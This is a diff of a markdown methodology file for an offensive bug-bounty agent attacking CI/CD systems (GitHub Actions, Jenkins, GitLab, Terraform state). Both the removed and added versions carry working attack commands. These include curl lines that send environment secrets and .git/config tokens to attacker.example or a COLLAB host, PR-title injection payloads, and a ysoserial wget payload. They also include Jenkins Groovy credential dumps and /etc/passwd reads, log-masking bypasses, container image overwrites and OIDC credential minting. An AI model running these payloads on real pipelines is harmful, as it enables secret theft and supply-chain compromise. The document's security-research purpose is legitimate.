@@ -135,252 +135,319 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-CICD — CI/CD Pipeline Security
-
 ## Crown Jewel Targets
 
-Jenkins `/script` console accessible = immediate RCE. GitHub Actions `pull_request_target` with untrusted input = secret exfil from fork PRs.
+CI/CD systems are the crown jewels of modern software orgs: they hold repository write tokens, cloud credentials, registry keys, and release signing keys, and they run attacker-reachable code paths. Bugs in this class are some of the highest-severity findings on HackerOne (multiple **Critical** reports) because a single workflow misconfiguration often escalates to **RCE + secret theft + supply-chain compromise of every downstream consumer**.
 
-**Highest-value findings:**
-- **Jenkins Script Console** — Groovy script execution on Jenkins server → full RCE → extract all credentials/secrets
-- **GitHub Actions `pull_request_target` injection** — workflow triggered on fork PR with `${{ github.event.pull_request.title }}` in shell command → attacker PR title = command injection → steal repo secrets
-- **GitLab Runner registration token** — found in config/logs → register own runner → steal CI secrets on next pipeline run
-- **Terraform state leakage** — `.tfstate` file in public S3/GCS → all infrastructure credentials, DB passwords, API keys
-- **GitHub Actions artifact leakage** — build artifacts publicly downloadable → binaries with embedded secrets, env vars in logs
+**Highest-value chains:**
+- **`pull_request_target` workflow injection (GitHub Actions)** — the single most reported bug in the class. `pull_request_target` (and `workflow_run`, `issue_comment`) runs *privileged*: base-repo context, `secrets.*`, and a read/write `GITHUB_TOKEN`. When such a workflow checks out `github.event.pull_request.head.sha` or interpolates untrusted `${{ github.event.* }}` values into `run:` scripts, any GitHub user can execute code in that privileged context via a fork PR (Critical; H1 #3619287/#3619288 DuckDuckGo, #2471956 Hyperledger). GitHub calls the combined pattern "Pwn Request".
+- **GITHUB_TOKEN / secret theft** — default token grants and secret handling are frequently over-permissioned; `actions/checkout` persists credentials into `.git/config` where any running code can read them; log masking is bypassable with `xxd`/`base64`/`rot13`. Leaked `ghs_` tokens grant write push/release/approve rights.
+- **Self-hosted runner compromise** — non-ephemeral self-hosted runners on public repos let any contributor (become one by merging a typo PR) gain RCE + persistence + internal-network access + theft of later jobs' tokens (GitHub's own `actions/runner-images` was hit — Critical).
+- **Jenkins** — unauthenticated `/script` Script Console = instant RCE (H1 #1492447 IBM, #1125329 DoD, both Critical); CLI at-file expansion (CVE-2024-23897) = arbitrary file read → secret stealing → Script Console RCE.
+- **GitLab CI job token (`CI_JOB_TOKEN`)** — an attacker-controlled job (or a leaked token) can read repos, swap the container registry, even obtain a *session token* of the user (CVE-2024-8641/12570); runner cache keys allowed cross-project cache read/write/poisoning (CVE-2017-0918, H1 #301432 Critical).
+- **Terraform state leakage** — `terraform.tfstate` is plaintext JSON containing DB passwords, IAM access keys, TLS private keys, connection strings; exposed via world-readable S3 buckets, committed `.tfstate`, or CI plan logs.
+- **Artifact leakage** — build artifacts (debug dumps, `.env`, keys) with loose retention are downloadable by any repo reader; a leaked `ghs_` token in a CodeQL debug artifact enabled a supply-chain path (CVE-2025-24362, "CodeQLEAKED").
 
----
-
-## Phase 1 — Jenkins Detection & Script Console
-
-```bash
-# Jenkins fingerprint
-curl -sI "https://$TARGET/jenkins" | grep -i "x-jenkins\|hudson"
-curl -sI "https://$TARGET/" | grep -i "x-jenkins"
-curl -s "https://$TARGET/jenkins/api/json" | python3 -m json.tool 2>/dev/null | head -10
-
-# Common Jenkins paths
-for path in /jenkins /jenkins/ /ci /build /bamboo "/:8080" "/:8443"; do
-  STATUS=$(curl -s -o /dev/null -w "%{http_code}" "https://$TARGET$path")
-  [ "$STATUS" != "404" ] && [ "$STATUS" != "000" ] && echo "$path: $STATUS"
-done
-
-# Script console (unauthenticated access = Critical)
-curl -s "https://$TARGET/jenkins/script" | grep -i "Script Console\|Groovy"
-curl -s "https://$TARGET/script" | grep -i "Script Console\|Groovy"
-
-# Execute Groovy script
-curl -s -X POST "https://$TARGET/jenkins/scriptText" \
-  --data-urlencode 'script=println("id".execute().text)' | head -5
-
-# Dump all credentials from Jenkins
-curl -s -X POST "https://$TARGET/jenkins/scriptText" \
-  --data-urlencode 'script=
-import com.cloudbees.plugins.credentials.*
-import com.cloudbees.plugins.credentials.common.*
-def creds = CredentialsProvider.lookupCredentials(StandardCredentials.class)
-creds.each { println it.id + " : " + (it.hasProperty("secret") ? it.secret : "") }
-'
-```
-
-## Phase 1b — Jenkins Specific CVEs & Exploits
-
-### CVE-2015-8103 — Deserialization RCE (Jenkins ≤ 1.638)
-```bash
-# Generate ysoserial payload
-java -jar ysoserial-master.jar CommonsCollections1 'wget myip:myport -O /tmp/a.sh' > payload.out
-
-# Exploit via RCE script
-./jenkins_rce.py jenkins_ip jenkins_port payload.out
-```
-
-### CVE-2018-1000861 — Auth/ACL Bypass (Jenkins < 2.150.1)
-```bash
-# Test if /securityRealm/user/admin/search returns valid data
-curl -k -4 -s https://$TARGET/securityRealm/user/admin/search/index?q=a
-# If returns valid data → vulnerable
-```
-
-### CVE-2019-1003030 — CheckScript RCE (Jenkins ≤ 2.63)
-```bash
-# Sandbox bypass via Groovy checkScript
-GET /jenkins/securityRealm/user/admin/descriptorByName/org.jenkinsci.plugins.scriptsecurity.sandbox.groovy.SecureGroovyScript/checkScript?sandbox=true&value=public%20class%20x%20%7B%20public%20x%28%29%7B%22ping%20-c%201%20xx.xx.xx.xx%22.execute()%7D%7D
-```
-
-### Default Credentials & Unauthenticated Dashboard
-```bash
-# Try admin/admin
-curl -s "https://$TARGET/login" | grep -i "jenkins"
-
-# Check for unauthenticated dashboard
-curl -s "https://$TARGET/" | grep -i "jenkins"
-# If no login form shown → dashboard is public
-```
+**Asset types that pay most:**
+- `.github/workflows/*.yml` using `pull_request_target`/`workflow_run`/`issue_comment` with untrusted event data in `run:`/`env:`
+- Jenkins instances on any port (8080/8081/8443/1443) with `/script` or `/cli` reachable
+- GitLab projects with shared runners, `masked: false` variables, or cache keys containing `../`
+- Public S3/GCS buckets hosting `terraform.tfstate*`, or `.tfstate` committed to git
+- Non-ephemeral self-hosted runners attached to public repos
+- Actions artifacts/caches retaining `ghs_`/`ghu_` tokens, `.env`, or private keys
 
 ---
 
-## Phase 2 — GitHub Actions Injection
+## Attack Surface Signals
 
-```bash
-# Find repos with pull_request_target + untrusted input
-# Search target org's workflows
-gh api graphql -f query='
-{
-  organization(login: "TARGET_ORG") {
-    repositories(first: 100) {
-      nodes {
-        name
-        defaultBranchRef { name }
-      }
-    }
-  }
-}' 2>/dev/null | jq -r '.data.organization.repositories.nodes[].name' | while read repo; do
-  # Check for pull_request_target workflows
-  gh api "repos/TARGET_ORG/$repo/contents/.github/workflows" 2>/dev/null | \
-    jq -r '.[].name' | while read wf; do
-    gh api "repos/TARGET_ORG/$repo/contents/.github/workflows/$wf" 2>/dev/null | \
-      jq -r '.content' | base64 -d 2>/dev/null | \
-      grep -l "pull_request_target" && echo "CANDIDATE: $repo/$wf"
-  done
-done
-
-# Grep downloaded workflow files for injection patterns
-grep -r "pull_request_target" .github/workflows/ --include="*.yml" 2>/dev/null | head -20
-grep -r 'github.event.pull_request' .github/workflows/ --include="*.yml" 2>/dev/null | \
-  grep -v "# " | head -20
-
-# INJECTION PATTERN (vulnerable):
-# on: pull_request_target
-# steps:
-#   - run: echo "${{ github.event.pull_request.title }}"  ← INJECTION POINT
-#
-# ATTACK: PR title = "; curl COLLAB_HOST/secrets?d=$(cat $GITHUB_TOKEN);"
 ```
+pull_request_target / workflow_run / issue_comment triggers (privileged, secret-bearing)
+${{ github.event.pull_request.head.sha }} / .head.ref / .head.repo.full_name checked out
+${{ github.event.pull_request.title }} / .body / github.event.comment.body in run:| env:
+uses: any/action@<tag> (floating tag, not pinned SHA); owner/action@main; unregistered namespace
+permissions: block absent or write-all
+actions/checkout without persist-credentials: false  -> GITHUB_TOKEN base64 in .git/config
+self-hosted runner: "Cleaning the repository" in run logs (non-ephemeral), reused labels
+Jenkins: /script, /scriptText, /cli, /api/json, /login reachable
+GitLab: $CI_JOB_TOKEN unmasked in logs, CI_REGISTRY_PASSWORD, cache:key with ../, glrt- tokens
+terraform.tfstate / .tfstate.backup in S3/GCS/committed; "terraform.tfstate.backup" dorks
+actions/upload-artifact entries with .env/dumps/.pem; configuration-cache-* gradle entries
+OIDC: ACTIONS_ID_TOKEN_REQUEST_URL + ID_TOKEN_REQUEST_TOKEN present
+```
+
+**Behavioral signals:**
+- Workflow logs contain `Cleaning the repository` → non-ephemeral self-hosted runner
+- `GET /script` returns the Groovy Script Console without auth → RCE
+- `GET /api/json` on Jenkins returns job listing unauthenticated
+- PR title/branch name (with a unique marker) appears in workflow run logs → expression injection witness
+- A `.tfstate` fetch returns `{"version":..., "backend":{"type":"s3"}}` with resource attributes and secret values
+- `docker login -u gitlab-ci-token -p $CI_JOB_TOKEN registry.gitlab.com` succeeds → job token reaches registry
 
 ---
 
-## Phase 3 — GitHub Actions Secrets in Logs
+## Step-by-Step Hunting Methodology
+
+### Phase 1 — Audit GitHub Actions workflows (source-level, no interaction)
 
 ```bash
-# Check if GitHub Actions logs are publicly accessible
-# Some orgs have public repos with exposed runs
-
-# List recent workflow runs
-gh api "repos/TARGET_ORG/TARGET_REPO/actions/runs" 2>/dev/null | \
-  jq '.workflow_runs[:5] | .[] | {id: .id, name: .name, status: .status}'
-
-# Download logs for a run
-gh api "repos/TARGET_ORG/TARGET_REPO/actions/runs/RUN_ID/logs" 2>/dev/null > /tmp/run-logs.zip
-unzip /tmp/run-logs.zip -d /tmp/run-logs/
-grep -riE "(secret|password|token|key|credential)" /tmp/run-logs/ | grep -v "::add-mask::"
-
-# Check artifacts
-gh api "repos/TARGET_ORG/TARGET_REPO/actions/runs/RUN_ID/artifacts" 2>/dev/null
+# Clone or API-read the in-scope repo, then:
+rg -n -i "pull_request_target|workflow_run|issue_comment" .github/workflows/
+rg -n "github\.event\.(pull_request|issue|comment)" .github/workflows/ | rg "run:|with:"
+rg -n "persist-credentials" .github/workflows/          # absence = token on disk
+rg -n "uses:" .github/workflows/ | rg "@v?[0-9]+|@main|@master"   # unpinned
+rg -n -i "permissions:|write-all" .github/workflows/
+rg -n -i "secrets\." .github/workflows/ | rg "npm install|pip install|make|test|build"
 ```
 
----
+### Phase 2 — `pull_request_target` RCE + GITHUB_TOKEN exfil (HIGHEST VALUE)
 
-## Phase 4 — GitLab CI Misconfigurations
+Conditions: a privileged-trigger workflow runs attacker-reachable code or interpolates `${{ github.event.* }}` into a shell. Fork → plant a malicious file the workflow will execute → open PR.
 
 ```bash
-# GitLab Runner registration token (allows registering attacker runner)
-# Often found in:
-# - /etc/gitlab-runner/config.toml (if LFI/RFI)
-# - GitLab settings page (screenshot in docs, Slack, etc.)
-# - Error logs
-# - CI/CD variables if misconfigured
+# In the malicious file executed under pull_request_target (privileged context):
+env | base64 | curl -s -d @- https://attacker.example/collect
+# GITHUB_TOKEN from checked-out repo credentials (persist-credentials default true)
+curl -s -d "$(cat "$GITHUB_WORKSPACE"/.git/config | base64 -w0)" https://attacker.example/collect
+xxd -p "$GITHUB_WORKSPACE"/.git/config | base64   # encoding that defeats log masking (H1 #2471956)
+# Prove write impact with the stolen token (approve your own PR)
+curl -s -X POST -H "Authorization: token ${GITHUB_TOKEN}" \
+  -H "Accept: application/vnd.github+json" \
+  https://api.github.com/repos/{owner}/{repo}/pulls/{n}/reviews \
+  -d '{"event":"APPROVE","body":"LGTM"}'
+```
 
-# Check for exposed GitLab instances
-curl -s "https://$TARGET/gitlab/" | grep -i "GitLab"
-curl -s "https://$TARGET/-/admin/runners" | grep -i "token\|runner"
+Stealth exfil variants: dump secrets into an `actions/upload-artifact`, or base64 them into a commit pushed on the PR. **Gate:** run a dry-run witness (unique marker echoed from PR title/branch into logs) before any full exploit; never run the full exploit on prod without approval.
 
-# API access with default/stolen token
-curl -s "https://$TARGET/api/v4/runners?type=instance_type" \
-  -H "PRIVATE-TOKEN: TOKEN"
+Automated triage: `gato` (praetorian) `gato enum -s <owner/repo>`; CodeQL `actions-untrusted-checkout-critical`; `zizmor`.
 
-# Check GitLab CI config for secret exposure
-curl -s "https://raw.githubusercontent.com/TARGET_ORG/TARGET_REPO/main/.gitlab-ci.yml"
+### Phase 3 — Expression injection (`${{ ... }}` of untrusted event data)
+
+```bash
+# PR title / branch / issue body that lands inside a run: step
+Title:    feature;curl${IFS}https://attacker.example/x?d=$(echo${IFS}${GITHUB_TOKEN}|base64)
+Branch:   test";${IFS}echo${IFS}"pwnd";#
+# GHSL-2023-181 PoC pattern: --branch "${{ github.event.pull_request.head.ref }}"
+```
+
+### Phase 4 — Jenkins unauth Script Console RCE + CVE-2024-23897
+
+```bash
+curl -s "https://jenkins/script" --data-urlencode 'script=println "id".execute().text'
+# CVE-2024-23897 CLI arbitrary file read (at-file expansion) — unauth up to 3 lines
+java -jar jenkins-cli.jar -s https://jenkins -noCertificateCheck sample
+java -jar jenkins-cli.jar -s https://jenkins connect-node '@"/etc/passwd"'
+# CSWSH (CVE-2024-23898): ws://jenkins/cli?remoting=false + UUID Session header
+```
+
+Groovy escalation primitives: `Jenkins.instance.getRootDir()`, `new File('/var/lib/jenkins/...').write(...)` webshell, credential read via `Jenkins.instance.getExtensionList(hudson.security.ACL)`.
+
+### Phase 5 — GitLab CI job token abuse + cache poisoning
+
+```bash
+docker login -u gitlab-ci-token -p "$CI_JOB_TOKEN" registry.gitlab.com
+docker push evil/image                          # overwrite victim image (token outlives job 15min)
+curl -H "JOB-TOKEN: $CI_JOB_TOKEN" https://gitlab.com/api/v4/projects/<id>/variables
+# Runner cache poisoning (CVE-2017-0918): cache: key: ../<victim-project-id>/<key>
+#   with policy: pull (read) or push (poison) — needs project-id enumeration
+# Session-token chain (CVE-2024-8641/12570): audit endpoints the job token can reach
+```
+
+### Phase 6 — Terraform state exposure
+
+```bash
+curl -s https://<bucket>.s3.amazonaws.com/terraform.tfstate | jq -r \
+  '.resources[] | select(.type=="aws_iam_access_key") | .instances[].attributes'
+rg -o 'aws_secret_access_key[^,}]*|password[^,}]*|private_key[^,}]*' terraform.tfstate
+aws sts get-caller-identity --access-key-id AKIA... --secret-access-key ...  # live-proof
+# Bucket enumeration (authorized scope only)
+ffuf gates: https://<name>.s3.amazonaws.com/terraform.tfstate
+aws s3 ls s3://<bucket>/ && aws s3 cp s3://<bucket>/terraform.tfstate .
+```
+
+### Phase 7 — Artifacts / caches / OIDC
+
+```bash
+curl -s -H "Authorization: token $GITHUB_TOKEN" \
+  https://api.github.com/repos/{owner}/{repo}/actions/artifacts
+# OIDC abuse: mint cloud creds
+curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+  "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | jq -r .value
+aws sts assume-role-with-web-identity --role-arn arn:aws:iam::...:role/<ci-role> \
+  --role-session-name poc --web-identity-token <token>   # if trust policy sub='repo:owner/repo'
 ```
 
 ---
 
-## Phase 5 — Terraform State File Leakage
+## Payload & Detection Patterns
 
+**`pull_request_target` exfil payload (file executed by the privileged workflow):**
 ```bash
-# Terraform state files in public cloud storage
-# Try common bucket/path patterns
-TARGETS=(
-  "https://TARGET.s3.amazonaws.com/terraform.tfstate"
-  "https://s3.amazonaws.com/TARGET-terraform/terraform.tfstate"
-  "https://TARGET-infra.s3.amazonaws.com/terraform.tfstate"
-  "https://storage.googleapis.com/TARGET-terraform/terraform.tfstate"
-  "https://TARGET.blob.core.windows.net/terraform/terraform.tfstate"
-)
-
-for URL in "${TARGETS[@]}"; do
-  STATUS=$(curl -s -o /tmp/tfstate_test -w "%{http_code}" "$URL")
-  if [ "$STATUS" = "200" ]; then
-    echo "[+] FOUND: $URL"
-    cat /tmp/tfstate_test | python3 -m json.tool 2>/dev/null | \
-      grep -i "password\|secret\|key\|token" | head -20
-  fi
-done
-
-# Also check .terraform directory in repos
-gh search code --owner TARGET_ORG "terraform.tfstate" --limit 10 2>/dev/null
-gh search code --owner TARGET_ORG "backend \"s3\"" --limit 10 2>/dev/null
+env | base64 | curl -s -d @- https://attacker.example/collect
+xxd -p "$GITHUB_WORKSPACE"/.git/config | base64
 ```
 
----
-
-## Phase 6 — Build Artifact Analysis
-
-```bash
-# Download publicly available build artifacts
-# GitHub: Actions → Artifacts (if public repo)
-# Docker Hub: pull image and inspect layers
-
-# Docker image secret scanning
-docker pull TARGET_ORG/TARGET_IMAGE:latest 2>/dev/null
-docker history TARGET_ORG/TARGET_IMAGE:latest 2>/dev/null | grep -i "env\|key\|secret\|pass"
-docker inspect TARGET_ORG/TARGET_IMAGE:latest | python3 -m json.tool | grep -i "env\|secret"
-
-# Extract all layers
-docker save TARGET_ORG/TARGET_IMAGE:latest | tar -xvC /tmp/image-layers/
-find /tmp/image-layers/ -name "*.json" | xargs grep -l "secret\|password\|key"
-
-# Scan with trufflehog
-trufflehog docker --image TARGET_ORG/TARGET_IMAGE:latest 2>/dev/null
+**Expression injection in PR title/branch:**
+```
+feature;curl${IFS}https://attacker.example/x?d=$(echo${IFS}${GITHUB_TOKEN}|base64)
+test";${IFS}echo${IFS}"pwnd";#
 ```
 
+**Jenkins Script Console RCE:**
+```groovy
+println "id".execute().text
+```
+
+**Detection responses:**
+```
+# Confirmed pull_request_target RCE:
+fork PR runs attacker code under the privileged context; GITHUB_TOKEN/secret exfiltrated and
+demonstrated write (approve/merge/push)
+
+# Confirmed expression injection:
+unique marker from PR title/branch appears verbatim in workflow run logs
+
+# Confirmed Jenkins RCE:
+/script returns "uid=0(root) gid=0" or the executed command output
+
+# Confirmed CVE-2024-23897:
+connect-node '@"/etc/passwd"' reflects file lines in the error message
+
+# Confirmed state leak:
+tfstate contains live aws_secret_access_key and sts get-caller-identity succeeds
+
+# Confirmed job-token abuse:
+docker push of a tag overwrites a victim image, or /api/v4/projects/<id>/variables returns values
+```
+
+**Oracle rules:** 1) baseline the normal response first; 2) for RCE the oracle is executed-command output or a verifiable write/state change (approved PR, pushed branch, assumed role); for disclosure it is the secret value captured verbatim; 3) two consecutive reproducible results = confirmed. **Program-scope cautions (GitHub BB):** intentional secret disclosure in non-standard encodings and intentional CPU/network abuse are ineligible; `169.254.169.254` metadata + runner root are expected features.
+
 ---
 
-## Chain Table
+## Common Root Causes
 
-| CI/CD finding | Chain to | Impact |
-|--------------|----------|--------|
-| Jenkins script console | Dump all credentials from credential store | Critical |
-| GitHub Actions injection | Exfil `GITHUB_TOKEN` or org secrets | Critical |
-| Terraform state exposed | All infrastructure passwords/API keys | Critical |
-| GitLab runner token | Register malicious runner → steal pipeline secrets | Critical |
-| Docker image secrets | Cloud credentials, DB passwords | High/Critical |
-| Actions logs with secrets | Direct credential use | High |
+1. **`pull_request_target` + untrusted checkout** — checking out or executing PR-controlled code in a privileged, secret-bearing workflow.
+2. **Expression injection** — interpolating `${{ github.event.* }}` values into `run:`/`env:` instead of passing via env vars.
+3. **GITHUB_TOKEN / secrets hygiene** — missing `permissions:` block, `persist-credentials: true` default, secrets echoed/logged, multiline secrets defeating `add-mask`.
+4. **Self-hosted runners on public repos** — non-ephemeral, no approval gate for fork PRs.
+5. **Cloud OIDC trust policies too broad** — `sub` matching only `repo:owner/name` (not ref/environment), letting any PR assume a production role.
+6. **Jenkins** — `/script` reachable unauth; CLI enabled with at-file expansion; anonymous Overall/Read.
+7. **GitLab job-token scope** — job token can reach endpoints/registry beyond its project; cache keys un-scoped (`../`).
+8. **Terraform state** — committed or world-readable `.tfstate`; plan output piped into CI logs.
+9. **Artifacts & caches** — loose retention, public download, secrets in debug artifacts (CodeQLEAKED).
+10. **Third-party actions & supply chain** — floating tags, unregistered namespaces, compromised tags (tj-actions CVE-2025-30066).
 
 ---
 
-## Validation
+## Bypass Techniques
 
-- ✅ Jenkins: Groovy `"id".execute().text` returns `uid=xxx`
-- ✅ Actions injection: COLLAB receives `GITHUB_TOKEN` from malicious PR
-- ✅ Terraform state: JSON file contains resource passwords/API keys in plaintext
-- ✅ Docker image: layer inspection or trufflehog reveals embedded secrets
+- **Log-masking bypass for GITHUB_TOKEN** — `::add-mask::` only masks the exact secret string; encode with `base64`/`xxd`/`rot13` before logging, or read `/proc/*/environ`/`ps auxeww`; multiline secrets are not masked (toolkit `core.setSecret` limitation).
+- **`pull_request_target` label gate bypass** — a `safe-to-test` label is a stop-gap: race label→push, or trigger via `issue_comment`/`workflow_run` which skip the gate.
+- **Fork checkout redirect** — if the workflow checks out the head repo but runs only trusted steps, abuse `github.event.pull_request.head.repo.full_name` substitution to swap the checked-out content anyway.
+- **CVE-2024-23897 full-file read** — with any read access, error-reflects-file-lines via `connect-node '@"/path"'"` reads the whole file through known-username + connect-to-node error reflection.
+- **Job token outlives the job** — `CI_JOB_TOKEN` can be exchanged for a 15-min registry token via `POST /jwt/auth` after the job ends (docker login pattern).
+- **Cache poisoning persistence** — poison a `configuration-cache-*` (gradle) or `node_modules` Actions cache entry from a fork-PR job; main-branch release jobs then consume poisoned state (CVE-2023-30853).
+- **Encoded/rot13 secret echo** — `echo "$SECRET" | base64 -w0`, `tr 'A-Za-z' 'N-ZA-Mn-za-m'`, `xxd -p` defeat most secret scanners and log masking.
+- **tfstate via plan logs** — if the state file itself is blocked, `terraform plan`/`apply` diffs in CI logs still expose secret attribute values (resources with `# forces replacement`).
 
-**Severity:**
-- Jenkins script console: Critical
-- Actions injection → secret exfil: Critical
-- Terraform state with creds: Critical
-- Docker image with secrets: High/Critical
-- CVSS 3.1: Critical (9.8 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H) — CI/CD pipeline compromise
-- CVSS 3.1: High (8.6 AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N) — secret exfiltration
+---
+
+## Gate 0 Validation
+
+Before reporting, you must demonstrate ONE of these with a full request→response pair (or workflow run + artifact), reproduced more than once:
+
+1. **Actual code execution (RCE)** — `id` output via Jenkins `/script`, or attacker code running under `pull_request_target` with a captured command result — not merely a reachable endpoint.
+2. **Secret/credential disclosure captured verbatim** — GITHUB_TOKEN/`ghs_`, cloud access key, `.tfstate` secret, or CI secret value exfiltrated and shown (redacted in the report).
+3. **Write primitive proven end-to-end** — approve/merge/push a PR, overwrite a container image tag, or `sts assume-role-with-web-identity` returns temporary creds.
+4. **Cross-project/privileged action proven** — job token reads a project's variables or another project's cache; an identity reads a resource it must not.
+
+**NOT EXPLOITED (at most POTENTIAL):**
+- A workflow using `pull_request_target` that never runs untrusted code and has no event interpolation in `run:`
+- `/script` that redirects to login (200 but auth-walled)
+- A `.tfstate` that is 404/denied, or bucket enumeration that only finds AccessDenied
+- "Workflow exists with the CVE-indicated pattern" without a live witness/execution
+
+Severity guide: `pull_request_target` RCE + token theft / Jenkins unauth RCE (Critical 9.8); GitLab cache-poison RCE (Critical 9.0); Jenkins CLI file read (High 7.5); Terraform state / artifact secret leak (High 7.5); unpinned-action supply chain (Medium); blocked-user token reuse (Medium).
+
+---
+
+## Real Impact Examples
+
+**Scenario A — RCE + PAT exfiltration via `pull_request_target` (H1 #3619288 DuckDuckGo, Critical).** `auto-respond-pr.yml` checked out the fork as "base" and ran it with `PRIVACY_CONFIG_PAT`, `ASANA_ACCESS_TOKEN`, `GH_RO_PAT` in scope — a direct supply chain to every DDG browser. Lesson: a `pull_request_target` that runs fork code with repo secrets is repo + downstream-supply-chain compromise, not "a CI bug".
+
+**Scenario B — `pull_request_target` into the release pipeline (H1 #3619287 DuckDuckGo, Critical).** `semver-label.yml` exfiltrated `ANTHROPIC_API_KEY` and manipulated labels to drive a release pipeline affecting every DDG browser. Lesson: exfil a secret AND demonstrate the resulting release/write path to justify Critical.
+
+**Scenario C — Public Jenkins `/script` RCE (H1 #1492447 IBM, #1125329 DoD, Critical).** Unauthenticated Groovy Script Console gave `println "ls".execute().text` command execution. Lesson: `/script` reachable without auth is an instant-Critical class — prove with a harmless `id`/`ls` output, then stop.
+
+**Scenario D — GitLab CI runner cache poisoning (H1 #301432 GitLab, Critical, CVE-2017-0918).** Cache key path traversal let a runner read/poison all other projects' caches → RCE on the victim's CI docker instance. Lesson: cross-project cache read/write is code execution in the victim's pipeline — demonstrate the poisoned artifact executing.
+
+**Scenario E — Docker secret disclosure via Actions cache poisoning (H1 #2410111 Hyperledger, High 8.9).** A fork-PR job poisoned the Actions cache used by a release workflow, leaking a Docker secret. Lesson: any untrusted job sharing a cache with a trusted release job is a secret-disclosure + poisoning vector.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 14 verified public HackerOne CI/CD disclosures and 14 verified CVEs (confirmed against the ajaysenr disclosed-reports archive, vendor advisories, and NVD). Coverage: **14 cited-by-ID + 14 CVEs + 0 fabricated**. Excluded: playbook-only IDs (#1520106/#1489813/#1615012/#1536163 — no archive entry, bugbounty.info single-source), unpublished runner-images report IDs, and CVEs without confirmed 3.x scores (CVE-2020-13347, 2025-24362, 2025-47928, 2023-30853, 2019-15589).
+
+**HackerOne reports:**
+- **#3619288** — DuckDuckGo: RCE + PAT exfil via `pull_request_target` (auto-respond-pr.yml) — **Critical**.
+- **#3619287** — DuckDuckGo: RCE + supply chain via `pull_request_target` (semver-label.yml, ANTHROPIC_API_KEY) — **Critical**.
+- **#2471956** — Linux Foundation Decentralized Trust: code exec on runner via PR name — Medium 6.0.
+- **#3387969** — Anthropic: prompt injection in Claude Code AI agent → API key + GITHUB_TOKEN theft — Critical 9.3.
+- **#3556799** — Anthropic: claude-code-action tag-mode → RCE + token exfil — Critical.
+- **#3544297** — GitHub: Copilot Agent prompt injection → GITHUB_TOKEN leak via pushed commit — High.
+- **#2410111** — Linux Foundation Decentralized Trust: Docker secret disclosure via Actions cache poisoning — High 8.9.
+- **#1439355** — Shopify: GitHub base-action namespace takeover (MirrorNG/unity-runner) — Low 3.6.
+- **#1492447** — IBM: public Jenkins `/script` RCE/LFI — **Critical**.
+- **#1125329** — U.S. Dept of Defense: unauth RCE via `/_script` — **Critical**.
+- **#258117** — Snapchat: RCE/LFI on test Jenkins via auth-flow bypass — Medium.
+- **#579760** — Django: Jenkins unauth RCE on djangoci.com — High (out of bounty scope).
+- **#301432** — GitLab: CI runner cache read/poison → RCE on victim CI — **Critical 9.0** (CVE-2017-0918).
+- **#497047** — GitLab: blocked user keeps git access via hung-job CI/CD token — Medium (CVE-2019-15589).
+
+**CVEs:**
+- **CVE-2024-23897** — Jenkins CLI `@file` at-expansion unauth arbitrary file read → Script Console RCE — **9.8, in CISA KEV**.
+- **CVE-2024-23898** — Jenkins CLI WebSocket CSWSH → execute CLI as victim — 9.3.
+- **CVE-2025-30066** — tj-actions/changed-files supply-chain (23,000+ repos, secrets printed to logs) — 8.6.
+- **CVE-2025-47928** — spotipy `pull_request_target` RCE + token exfil → repo takeover — Critical (GHSA).
+- **CVE-2023-30853** — gradle-build-action config-cache secrets in Actions cache — High.
+- **CVE-2025-24362** — CodeQL debug artifacts leak `ghs_` token ("CodeQLEAKED") — vendor advisory.
+- **CVE-2017-0918** — GitLab runner cache traversal → RCE on victim CI — 9.0.
+- **CVE-2019-15589** — GitLab blocked-user token reuse — Medium.
+- **CVE-2022-2251** — GitLab Runner branch-name command injection — 8.0 NVD.
+- **CVE-2020-13347** — GitLab Runner `DOCKER_AUTH_CONFIG` cmd injection on Windows — NVD.
+- **CVE-2024-8641 / CVE-2024-12570** — GitLab `CI_JOB_TOKEN` → victim session token — 6.7.
+- **CVE-2024-5655** — GitLab MR re-targeting → pipeline as another user — 9.6.
+- **CVE-2024-31989** — Argo CD Redis reachable from unauth pod → cluster-controller priv-esc — 9.0.
+- **CVE-2024-22424** — Argo CD CSRF via non-JSON content-type — 8.3.
+
+**Excluded (unverifiable / no confirmed source):**
+- **#1520106, #1489813, #1615012, #1536163** — listed only by bugbounty.info; no ajaysenr archive entry, H1 pages are JS-walled; do not cite.
+- **actions/runner-images & DeepSpeed self-hosted-runner reports** — real research (DEF CON 32 "Grand Theft Actions"), but report IDs never published; reference as case study only.
+- **CVE-2020-13347, 2025-24362, 2025-47928, 2023-30853, 2019-15589** — no 3.x base score confirmed this pass; vendor labels only.
+
+---
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (workflow file, trigger, payload, fork-PR or HTTP request→response pairs, any recovered token) to the subagent.
+2. The subagent must independently **re-execute the PoC against the live target** (re-run the workflow, re-submit the CLI command, re-fetch the state file) and confirm code execution, a verifiable write primitive, or verbatim secret lines — not restate the hypothesis.
+3. For disclosure findings, the subagent must re-fetch the secret source (state file, artifact, log, endpoint) and confirm the sensitive artifacts appear verbatim.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+
+This gate prevents "workflow pattern suggests the CVE", "endpoint reachable but auth-walled", and "200 but no data" false positives from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-source-leak`** — `.tfstate`, `.env`, `.git`, artifact and log leakage are the discovery path into CI secrets; the CodeQLEAKED/tj-actions classes overlap directly.
+- **`hunt-rce`** — Jenkins Script Console, GitLab runner command injection, and pull_request_target code exec are RCE chains; cross-reference for escalation after secret theft.
+- **`hunt-supply-chain` (dependency-confusion)** — unregistered action namespaces (H1 #1439355) and compromised action tags (tj-actions) are the CI side of dependency confusion.
+- **`hunt-llm-ai`** — AI-agent-in-Actions prompt injection (H1 #3387969/#3556799/#3544297) is an emerging Critical class inside CI.
+- **`hunt-cloud-misconfig` / `hunt-cloud-iam-deep`** — OIDC federation abuse and Terraform-state cloud creds pivot into cloud IAM.
+- **`hunt-k8s`** — self-hosted runners on K8s (ARC) and runner registry access chain into cluster primitives.
+- **`security-arsenal`** — `gato`, `zizmor`, `actionlint`, `jenkins-cli.jar`, `nuclei` (CVE-2024-23897, jenkins panels), `trufflehog`, `gitleaks`, `s3scanner`.
